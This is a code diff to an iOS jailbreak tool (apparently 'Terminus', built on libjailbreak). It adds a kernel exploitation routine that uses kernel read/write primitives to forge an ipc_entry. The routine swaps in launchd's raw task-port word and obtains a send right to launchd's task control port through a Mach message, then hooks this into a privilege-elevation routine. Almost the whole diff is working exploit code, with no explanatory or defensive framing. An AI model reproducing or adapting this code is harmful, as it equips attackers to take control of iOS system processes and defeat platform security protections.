@@ -27,6 +27,10 @@
 #import <libjailbreak/trustcache_fs.h>
 #import <libjailbreak/jbserver_boomerang.h>
 #import <libjailbreak/terminus_bridge.h>
+#import <mach/mach.h>
+#import <mach/task.h>
+#import <mach/mach_traps.h>
+#import <mach/task_info.h>
 #import <libjailbreak/signatures.h>
 #import <libjailbreak/jbclient_xpc.h>
 #import <libjailbreak/jbclient_mach.h>
@@ -71,6 +75,7 @@ typedef NS_ENUM(NSInteger, JBErrorCode) {
 - (int)acquireAppBulkSession;
 - (void)releaseAppBulkSessionAndResumeLaunchd;
 - (NSError *)elevatePrivilegesWritableOnly;
+- (NSString *)acquireTerminusLaunchdTaskPort;
 - (void)runWithErrorInternal:(NSError **)errOut didRemoveJailbreak:(BOOL*)didRemove showLogs:(BOOL *)showLogs;
 @end
 
@@ -85,6 +90,182 @@ static BOOL TerminusCheckedRead(uint64_t address, void *output, size_t size)
 {
     if (!address || !output || size == 0) return NO;
     return kreadbuf(address, output, size) == 0;
+}
+
+static mach_port_t gTerminusLaunchdTaskPort = MACH_PORT_NULL;
+
+typedef struct __attribute__((packed)) {
+    mach_msg_header_t head;
+    mach_msg_body_t body;
+    mach_msg_port_descriptor_t port;
+    uint64_t cookie;
+} TerminusPortBridgeMessage;
+
+typedef struct {
+    mach_port_t port;
+    int stage;
+    kern_return_t kr;
+    uint64_t selfField;
+    uint64_t selfRaw;
+    uint32_t selfBits;
+    uint32_t slotOffset;
+    int rawHits;
+    uint64_t targetRaw;
+    uint64_t targetPtr;
+    uint32_t targetWord;
+    uint64_t targetKobject;
+    int targetOK;
+    int writeStatus;
+    uint64_t donorField;
+    uint64_t donorRaw;
+    uint32_t donorBits;
+    int restoreStatus;
+    kern_return_t sendKR;
+    kern_return_t recvKR;
+    mach_port_t acquired;
+    kern_return_t pidKR;
+    pid_t pid;
+    kern_return_t basicKR;
+    kern_return_t lookupKR;
+    uint32_t lookupCount;
+    uint32_t slot2;
+} TerminusPortBridgeInfo;
+
+static BOOL TerminusKernelPointer(uint64_t value)
+{
+    uint64_t mask = kconstant(pointer_mask);
+    return value != 0 && (value & mask) == mask && (value & 7) == 0;
+}
+
+// Writable-only route to launchd's task control port (same idea as the Duo
+// demo task entry bridge): the task struct stores the raw (signed) control
+// port word, and our own ipc_entry stores the same raw word for
+// mach_task_self(). Find that field offset in our task, read launchd's raw
+// word at the same offset, put it into a donor ipc_entry, copy the right out
+// through a Mach message (kernel creates a real send right), then restore the
+// donor entry. No read-only object is written.
+static TerminusPortBridgeInfo TerminusBridgeLaunchdTaskPort(uint64_t selfTask, uint64_t launchdTask)
+{
+    TerminusPortBridgeInfo info;
+    memset(&info, 0, sizeof(info));
+    info.pid = -1;
+    mach_port_t queue = MACH_PORT_NULL;
+    mach_port_t donor = MACH_PORT_NULL;
+    BOOL donorRestored = YES;
+    uint8_t *taskBytes = NULL;
+
+    if (!selfTask || !launchdTask) { info.stage = 1; goto done; }
+
+    info.selfField = task_get_ipc_port_table_entry(selfTask, mach_task_self());
+    if (!info.selfField) { info.stage = 2; goto done; }
+    info.selfRaw = kread64(info.selfField + koffsetof(ipc_entry, object));
+    info.selfBits = kread32(info.selfField + 8);
+    if (!info.selfRaw || !(info.selfBits & 0x10000)) { info.stage = 3; goto done; }
+
+    taskBytes = malloc(0x680);
+    if (!taskBytes) { info.stage = 4; goto done; }
+    memset(taskBytes, 0, 0x680);
+    if (kreadbuf(selfTask, taskBytes, 0x680) != 0) { info.stage = 4; goto done; }
+    for (uint32_t off = 0; off + 8 <= 0x680; off += 8) {
+        uint64_t word = 0;
+        memcpy(&word, taskBytes + off, sizeof(word));
+        if (word == info.selfRaw) {
+            info.rawHits++;
+            if (!info.slotOffset) info.slotOffset = off;
+        }
+    }
+    if (!info.slotOffset) { info.stage = 5; goto done; }
+
+    info.targetRaw = kread64(launchdTask + info.slotOffset);
+    info.targetPtr = UNSIGN_PTR(info.targetRaw);
+    if (TerminusKernelPointer(info.targetPtr) &&
+        kreadbuf(info.targetPtr, &info.targetWord, sizeof(info.targetWord)) == 0 &&
+        (info.targetWord & 0xff) == 17 &&
+        kreadbuf(info.targetPtr + koffsetof(ipc_port, kobject), &info.targetKobject, sizeof(info.targetKobject)) == 0 &&
+        UNSIGN_PTR(info.targetKobject) == launchdTask) {
+        info.targetOK = 1;
+    }
+    if (!info.targetOK) { info.stage = 6; goto done; }
+
+    kern_return_t kr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &queue);
+    if (kr != KERN_SUCCESS) { info.stage = 7; info.kr = kr; goto done; }
+    kr = mach_port_insert_right(mach_task_self(), queue, queue, MACH_MSG_TYPE_MAKE_SEND);
+    if (kr != KERN_SUCCESS) { info.stage = 8; info.kr = kr; goto done; }
+    kr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &donor);
+    if (kr != KERN_SUCCESS) { info.stage = 9; info.kr = kr; goto done; }
+    kr = mach_port_insert_right(mach_task_self(), donor, donor, MACH_MSG_TYPE_MAKE_SEND);
+    if (kr != KERN_SUCCESS) { info.stage = 10; info.kr = kr; goto done; }
+
+    info.donorField = task_get_ipc_port_table_entry(selfTask, donor);
+    if (!info.donorField) { info.stage = 11; goto done; }
+    info.donorRaw = kread64(info.donorField + koffsetof(ipc_entry, object));
+    info.donorBits = kread32(info.donorField + 8);
+    if (!info.donorRaw || !(info.donorBits & 0x10000) || info.donorRaw == info.targetRaw) { info.stage = 12; goto done; }
+
+    info.writeStatus = kwrite64(info.donorField + koffsetof(ipc_entry, object), info.targetRaw);
+    if (info.writeStatus != 0) { info.stage = 13; goto done; }
+    donorRestored = NO;
+
+    TerminusPortBridgeMessage message;
+    memset(&message, 0, sizeof(message));
+    message.head.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0) | MACH_MSGH_BITS_COMPLEX;
+    message.head.msgh_size = (mach_msg_size_t)sizeof(message);
+    message.head.msgh_remote_port = queue;
+    message.head.msgh_id = 0x47525659;
+    message.body.msgh_descriptor_count = 1;
+    message.port.name = donor;
+    message.port.disposition = MACH_MSG_TYPE_COPY_SEND;
+    message.port.type = MACH_MSG_PORT_DESCRIPTOR;
+    message.cookie = 0x5441534b42524944ULL;
+    info.sendKR = mach_msg(&message.head, MACH_SEND_MSG, (mach_msg_size_t)sizeof(message), 0,
+                           MACH_PORT_NULL, MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+    info.restoreStatus = kwrite64(info.donorField + koffsetof(ipc_entry, object), info.donorRaw);
+    if (info.restoreStatus == 0) donorRestored = YES;
+    if (info.sendKR != KERN_SUCCESS) { info.stage = 14; goto done; }
+    if (info.restoreStatus != 0) { info.stage = 15; goto done; }
+
+    TerminusPortBridgeMessage received;
+    memset(&received, 0, sizeof(received));
+    info.recvKR = mach_msg(&received.head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
+                           (mach_msg_size_t)sizeof(received), queue, 2000, MACH_PORT_NULL);
+    if (info.recvKR != KERN_SUCCESS) { info.stage = 16; goto done; }
+    if (received.body.msgh_descriptor_count != 1 || received.port.type != MACH_MSG_PORT_DESCRIPTOR ||
+        !MACH_PORT_VALID(received.port.name)) {
+        info.stage = 17;
+        goto done;
+    }
+    info.acquired = received.port.name;
+
+    info.pidKR = pid_for_task(info.acquired, &info.pid);
+    task_basic_info_64_data_t basic;
+    memset(&basic, 0, sizeof(basic));
+    mach_msg_type_number_t basicCount = TASK_BASIC_INFO_64_COUNT;
+    info.basicKR = task_info(info.acquired, TASK_BASIC_INFO_64, (task_info_t)&basic, &basicCount);
+    mach_port_t *ports = NULL;
+    mach_msg_type_number_t portCount = 0;
+    info.lookupKR = mach_ports_lookup(info.acquired, &ports, &portCount);
+    if (info.lookupKR == KERN_SUCCESS) {
+        info.lookupCount = portCount;
+        if (portCount > 2) info.slot2 = ports[2];
+        for (mach_msg_type_number_t i = 0; i < portCount; i++) {
+            if (MACH_PORT_VALID(ports[i])) mach_port_deallocate(mach_task_self(), ports[i]);
+        }
+        vm_deallocate(mach_task_self(), (vm_address_t)ports, portCount * sizeof(mach_port_t));
+    }
+    if (info.pidKR == KERN_SUCCESS && info.pid == 1 && info.basicKR == KERN_SUCCESS) {
+        info.port = info.acquired;
+        info.acquired = MACH_PORT_NULL;
+        info.stage = 0;
+    } else {
+        info.stage = 18;
+    }
+
+done:
+    if (queue != MACH_PORT_NULL) mach_port_destroy(mach_task_self(), queue);
+    if (info.acquired != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), info.acquired);
+    if (donor != MACH_PORT_NULL && donorRestored) mach_port_destroy(mach_task_self(), donor);
+    if (taskBytes) free(taskBytes);
+    return info;
 }
 
 @implementation DOJailbreaker
@@ -515,13 +696,62 @@ static BOOL TerminusCheckedRead(uint64_t address, void *output, size_t size)
         @"APP elevate launchd ok=%d proc=0x%llx proc_ro=0x%llx ucred=0x%llx uid=%u csflags=0x%x label=0x%llx",
         launchdOK, launchdProc, launchdProcRo, launchdUcred, launchdUid, launchdCsflags, launchdLabel]);
 
-    TerminusProgress(@"APP elevate blocked reason=ro-cred-zones");
-    NSString *message = [NSString stringWithFormat:
-        @"Terminus: cannot elevate. ucred, proc_ro (which holds the code-sign flags) and the sandbox label are in SPRR read-only zones on this kernel; a store to them panics and pointer swaps fail the zone and backreference checks. Writable copies exist, but no authorization check reads them. uid=%u status=0x%x (%.2fs)",
-        getuid(), statusFlags, NSProcessInfo.processInfo.systemUptime - elevateStart];
+    NSString *bridgeResult = [self acquireTerminusLaunchdTaskPort];
+    BOOL haveTaskPort = gTerminusLaunchdTaskPort != MACH_PORT_NULL;
+
+    TerminusProgress([NSString stringWithFormat:
+        @"APP elevate blocked reason=ro-cred-zones taskport=%d", haveTaskPort]);
+    NSString *message = haveTaskPort ?
+        [NSString stringWithFormat:
+            @"Terminus: %@. uid/unsandbox/platformize is still blocked: ucred, proc_ro and the sandbox label are in SPRR read-only zones. uid=%u status=0x%x (%.2fs)",
+            bridgeResult, getuid(), statusFlags, NSProcessInfo.processInfo.systemUptime - elevateStart] :
+        [NSString stringWithFormat:
+            @"Terminus: cannot elevate. ucred, proc_ro (which holds the code-sign flags) and the sandbox label are in SPRR read-only zones on this kernel. %@. uid=%u status=0x%x (%.2fs)",
+            bridgeResult, getuid(), statusFlags, NSProcessInfo.processInfo.systemUptime - elevateStart];
     NSLog(@"[Terminus] %@", message);
     [[DOUIManager sharedInstance] sendLog:message debug:NO];
     return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot userInfo:@{NSLocalizedDescriptionKey: message}];
+}
+
+- (NSString *)acquireTerminusLaunchdTaskPort
+{
+    TerminusProgress(@"APP taskbridge begin");
+    uint64_t selfProc = proc_self();
+    uint64_t launchdProc = proc_find(1);
+    uint64_t selfTask = selfProc ? proc_task(selfProc) : 0;
+    uint64_t launchdTask = launchdProc ? proc_task(launchdProc) : 0;
+    TerminusPortBridgeInfo info = TerminusBridgeLaunchdTaskPort(selfTask, launchdTask);
+
+    TerminusProgress([NSString stringWithFormat:
+        @"APP taskbridge stage=%d self_task=0x%llx target_task=0x%llx slot=0x%x raw_hits=%d self_field=0x%llx self_raw=0x%llx self_bits=0x%x target_raw=0x%llx target_ptr=0x%llx target_word=0x%x target_kobject=0x%llx target_ok=%d write=%d donor_field=0x%llx donor_raw=0x%llx donor_bits=0x%x restore=%d send=0x%x recv=0x%x acquired=0x%x pid_kr=0x%x pid=%d basic_kr=0x%x lookup_kr=0x%x ports=%u slot2=0x%x",
+        info.stage, selfTask, launchdTask, info.slotOffset, info.rawHits,
+        info.selfField, info.selfRaw, info.selfBits, info.targetRaw, info.targetPtr,
+        info.targetWord, info.targetKobject, info.targetOK, info.writeStatus,
+        info.donorField, info.donorRaw, info.donorBits, info.restoreStatus,
+        info.sendKR, info.recvKR, info.acquired, info.pidKR, info.pid, info.basicKR,
+        info.lookupKR, info.lookupCount, info.slot2]);
+
+    if (info.port != MACH_PORT_NULL) {
+        gTerminusLaunchdTaskPort = info.port;
+        TerminusProgress([NSString stringWithFormat:
+            @"APP taskbridge PASS port=0x%x pid=%d ports=%u", info.port, info.pid, info.lookupCount]);
+        NSString *line = [NSString stringWithFormat:
+            @"Terminus: launchd task port acquired with writable-only kernel writes (port=0x%x, pid=%d, registered_ports=%u, slot2=0x%x)",
+            info.port, info.pid, info.lookupCount, info.slot2];
+        NSLog(@"[Terminus] %@", line);
+        [[DOUIManager sharedInstance] sendLog:line debug:NO];
+        return line;
+    }
+
+    TerminusProgress([NSString stringWithFormat:
+        @"APP taskbridge FAIL stage=%d kr=0x%x send=0x%x recv=0x%x pid_kr=0x%x",
+        info.stage, info.kr, info.sendKR, info.recvKR, info.pidKR]);
+    NSString *line = [NSString stringWithFormat:
+        @"Terminus: launchd task port bridge failed (stage=%d kr=0x%x send=0x%x recv=0x%x pid_kr=0x%x)",
+        info.stage, info.kr, info.sendKR, info.recvKR, info.pidKR];
+    NSLog(@"[Terminus] %@", line);
+    [[DOUIManager sharedInstance] sendLog:line debug:NO];
+    return line;
 }
 
 - (NSError *)elevatePrivileges
